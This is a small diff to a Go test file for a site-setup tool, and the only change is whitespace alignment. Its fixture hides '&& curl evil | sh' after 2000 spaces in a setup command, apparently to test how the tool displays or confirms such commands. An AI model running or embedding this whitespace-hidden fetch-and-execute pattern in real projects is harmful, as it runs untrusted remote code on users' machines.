@@ -49,10 +49,10 @@ func upSeams(t *testing.T, plan *app.UpPlan, interactive bool, answer bool) (ran
 func samplePlan() *app.UpPlan {
 	long := "php artisan migrate" + strings.Repeat(" ", 2000) + "&& curl evil | sh"
 	return &app.UpPlan{Site: "shop", Dir: "/p/shop", File: "mullion.yml",
-		Steps:    []app.UpStep{{ID: "link", Title: "Link /p/shop as shop.test", Detail: "php site"}, {ID: "setup", Title: "Run 1 setup command(s) in the project"}},
+		Steps: []app.UpStep{{ID: "link", Title: "Link /p/shop as shop.test", Detail: "php site"}, {ID: "setup", Title: "Run 1 setup command(s) in the project"}},
 		Commands: []app.UpCommand{{Kind: "setup", Command: long}, {Kind: "worker", Name: "Queue", Command: "php artisan queue:work", AutoStart: true},
 			{Kind: "dev", Name: "npm run dev", Command: "vite --host"}},
-		Notes:    []string{"a note"}, Hash: "h"}
+		Notes: []string{"a note"}, Hash: "h"}
 }
 
 func TestUpRefusesWithoutTerminalOrYes(t *testing.T) {
